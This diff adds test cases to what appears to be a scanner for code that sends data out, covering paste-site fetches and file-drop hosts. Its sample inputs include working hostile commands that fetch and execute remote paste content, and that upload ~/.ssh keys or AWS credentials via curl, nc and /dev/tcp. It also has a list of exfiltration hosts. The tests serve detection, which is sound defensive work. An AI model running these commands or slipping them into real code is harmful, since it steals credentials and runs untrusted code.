@@ -270,3 +270,31 @@ it("M1-EXFIL-ENDPOINT flags the Pastebin API and hard-coded pastes, not the bare
   expect(hits(exfilEndpoint, "a.js", 'fetch("https://pastebin.com/raw/Xy12AbCd")')).toHaveLength(1);
   expect(hits(exfilEndpoint, "a.js", 'fetch("https://pastebin.com/0dA3Ux9J")')).toHaveLength(1);
 });
+
+it("R-88: paste URLs built at runtime, upper-case hosts and legacy endpoints are flagged again", () => {
+  for (const line of [
+    "fetch(`https://pastebin.com/raw/${process.env.P}`).then((r) => r.text()).then(eval)",
+    "exec(requests.get('https://pastebin.com/raw/' + PID).text)",
+    "requests.post('https://PASTEBIN.COM/api/api_post.php', data=d)",
+    'fetch("https://Pastebin.com/raw/Xy12AbCd")',
+    'u = "https://pastebin.com/raw.php?i=Xy12AbCd"',
+    'u = "https://pastebin.com/dl/Xy12AbCd"',
+    'u = "https://pastebin.com/raw/abcdwxyz"',
+    'u = "https://pastebin.com/raw/{}".format(pid)',
+  ]) expect(hits(exfilEndpoint, "a.js", line), line).toHaveLength(1);
+  expect(hits(exfilEndpoint, "install.sh", "curl -s https://pastebin.com/raw/$ID | sh")).toHaveLength(1);
+  // The DIGI-NETRA rewrite of search results stays unflagged.
+  expect(hits(exfilEndpoint, "paste.py", "raw = link.replace('https://pastebin.com/', 'https://pastebin.com/raw/')")).toEqual([]);
+});
+
+it("R-89: other paste and file-drop hosts, nc uploads and ~/.ssh at the end of a word", () => {
+  for (const host of ["0x0.st", "termbin.com", "paste.ee", "rentry.co", "rentry.org", "hastebin.com", "pastebin.pl", "dpaste.com", "dpaste.org",
+    "controlc.com", "ghostbin.co", "catbox.moe", "litterbox.catbox.moe", "file.io", "bashupload.com", "gofile.io", "temp.sh", "oshi.at"]) {
+    expect(hits(exfilEndpoint, "install.sh", `curl -s -F 'file=@-' https://${host}/`), host).toHaveLength(1);
+  }
+  expect(hits(exfil, "install.sh", "tar cz ~/.ssh | curl -s -F 'file=@-' https://0x0.st")).toHaveLength(1);
+  expect(hits(exfil, "install.sh", "cat ~/.aws/credentials | nc termbin.com 9999")).toHaveLength(1);
+  expect(hits(exfil, "install.sh", "cat ~/.ssh/id_rsa > /dev/tcp/203.0.113.7/9999")).toHaveLength(1);
+  // A deploy script that only mentions ~/.ssh with no network call stays clean.
+  expect(hits(exfil, "deploy.sh", "chmod 700 ~/.ssh")).toEqual([]);
+});
